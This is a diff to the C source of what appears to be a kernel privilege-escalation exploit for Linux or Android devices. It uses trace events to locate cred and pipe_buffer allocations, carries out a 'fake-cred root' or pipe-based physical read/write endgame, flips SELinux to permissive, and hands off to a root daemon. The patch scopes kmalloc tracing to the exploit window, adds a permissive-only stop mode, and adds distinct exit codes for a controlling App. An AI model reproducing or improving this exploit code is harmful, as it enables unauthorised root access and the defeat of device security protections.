@@ -231,6 +231,7 @@ static int g_held;
 static int g_fake_stage;
 static int g_exec_payload; /* ksu mode: run PAYLOAD_CMD as the fake-cred root */
 static int g_physrw;        /* physrw mode: pipe window instead of a fake cred */
+static int g_post_permissive; /* IC_POST_CHAIN=permissive: stop after SELinux + vr */
 static int g_cred_sig_adopted; /* discovery replaced the table's cred_req */
 static int g_full_shell;
 static int g_root_ok;
@@ -343,6 +344,24 @@ static unsigned long long u64(const unsigned char *b, size_t o)
     return v;
 }
 
+/* kmem:kmalloc / kmem:kmalloc_node events, owned exclusively by the
+ * pipe-physrw endgame window.  The pipe_buffer array is the one allocation
+ * the always-on set can never see: its kcalloc() lands in __kmalloc(),
+ * which fires kmem:kmalloc -- NOT the kmem:kmem_cache_alloc event the
+ * rss_stat triggers arm (the record layouts are byte-identical, so the
+ * endgame's size scan works unchanged once the event is on).  Scoped per
+ * window on purpose: the default flow must never carry kmalloc records,
+ * because a child's plain kmalloc(req 0xb8, alloc 0xc0) would be
+ * indistinguishable from a merged cred_jar record and would poison the
+ * next run's cred discovery. */
+static int physrw_kmalloc_events(int on)
+{
+    int rc = wr(TR "/events/kmem/kmalloc/enable", on ? "1" : "0");
+
+    wr(TR "/events/kmem/kmalloc_node/enable", on ? "1" : "0");
+    return rc;
+}
+
 static void enable_events(void)
 {
     static const char *evs[] = {
@@ -352,6 +371,9 @@ static void enable_events(void)
     };
     for (unsigned i = 0; i < sizeof(evs) / sizeof(evs[0]); i++)
         wr(TR "/events/kmem/rss_stat/trigger", evs[i]);
+    /* Clear a leftover from a run that died inside its endgame window --
+     * the enable outlives the process; see physrw_kmalloc_events above. */
+    (void)physrw_kmalloc_events(0);
 }
 
 static void drain_cpu(int cpu)
@@ -1284,7 +1306,7 @@ static void tmark(const char *stage)
     logf("[t] %-12s %ld ms\n", stage, now_ms() - g_t0);
 }
 
-static void park_forever(const char *why)
+static void park_exit(int code, const char *why)
 {
     /* Two different situations, deliberately handled differently.
      *
@@ -1310,7 +1332,14 @@ static void park_forever(const char *why)
     logf("[!] %s -- exiting (failed attempt; %s)\n", why,
          g_held ? "reboot before rerun" : "safe to retry");
     fflush(stdout);
-    _exit(1);
+    _exit(code);
+}
+
+/* Historical wrapper: every pre-endgame failure path exits with code 1
+ * (the App treats that as a plain chain failure). */
+static void park_forever(const char *why)
+{
+    park_exit(1, why);
 }
 
 /*
@@ -2772,14 +2801,21 @@ static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
      * (kcalloc 16 * 40 = 0x280) and the fill page (order-0 alloc) are
      * recorded on the traced cpu.  The array is allocated by pipe(2)
      * itself (alloc_pipe_info), so the window must open BEFORE the pipe
-     * syscall: tracing only around the fill write recorded just the fill
-     * page, and the array scan came back with zero records for this pid. */
+     * syscall -- and, decisively, the array's record lives in kmem:kmalloc,
+     * an event no other stage enables (kcalloc -> __kmalloc fires the
+     * kmalloc event, not the always-on kmem_cache_alloc one; that event
+     * mismatch, not the window order, is why real-device runs scanned
+     * 0 records).  Arm the kmalloc events for this window only. */
     pin(g_cpu);
+    if (physrw_kmalloc_events(1))
+        logf("[!] physrw: kmem:kmalloc enable failed; the array record will "
+             "not be in the window\n");
     trace_start();
     if (pipe(pfd))
     {
         logf("[-] physrw: pipe failed errno=%d\n", errno);
         trace_stop();
+        physrw_kmalloc_events(0);
         return -1;
     }
     w.rfd = pfd[0];
@@ -2788,9 +2824,11 @@ static int run_physrw_endgame(unsigned long long cred_va, int go_fd,
     {
         logf("[-] physrw: fill write failed errno=%d\n", errno);
         trace_stop();
+        physrw_kmalloc_events(0);
         return -1;
     }
     trace_stop();
+    physrw_kmalloc_events(0);
 
     n = read_cpu(g_cpu, raw, 48u << 20);
     if (n <= 0)
@@ -3827,6 +3865,17 @@ int main(int argc, char **argv)
     if (argc > 1 && !strcmp(argv[1], "fake"))
         g_fake_stage = 1;
 
+    /* 后利用链「仅 permissive」: the App passes the per-chain selection
+     * through the environment (IC_POST_CHAIN=full|permissive).  With
+     * "permissive" the run stops right after the SELinux stage and the vr
+     * de-tag (see the g_post_permissive stop in the ksu/physrw flow). */
+    {
+        const char *pc = getenv("IC_POST_CHAIN");
+
+        if (pc && !strcmp(pc, "permissive"))
+            g_post_permissive = 1;
+    }
+
     raw = malloc(48u << 20);
     if (!raw)
         return 1;
@@ -4369,6 +4418,19 @@ int main(int argc, char **argv)
         if (defeat_vr(g_child_task, raw))
             park_forever("vr de-tag failed");
         tmark("vr");
+        if (g_post_permissive)
+        {
+            /* IC_POST_CHAIN=permissive (后利用链「仅 permissive」): the flip
+             * itself was the objective -- stop here.  No cred endgame, no
+             * ksud handoff, nothing installed.  The vr de-tag above stays
+             * in: this process and the parked child (which exits once our
+             * pipes close) must not run the sys_exit probe on the way
+             * out, and a clean exit keeps the attempt retryable. */
+            logf("[+] post-chain permissive-only: SELinux is permissive; "
+                 "stopping (no endgame, no handoff)\n");
+            tmark("done");
+            return 0;
+        }
         if (g_physrw)
         {
             /* Utilization-path variant: swap the fake-cred plant for the
@@ -4378,7 +4440,11 @@ int main(int argc, char **argv)
              * page and the cred's own uid block before anything is
              * written. */
             if (run_physrw_endgame(R, go_fd, st_fd, raw))
-                park_forever("pipe-physrw endgame failed");
+                /* Exit code 2 keeps the partial success observable: the
+                 * SELinux flip and the vr de-tag DID land, only the pipe
+                 * window did not.  The App reports that as a retryable
+                 * endgame failure instead of a full chain failure. */
+                park_exit(2, "pipe-physrw endgame failed");
             tmark("physrw");
         }
         else
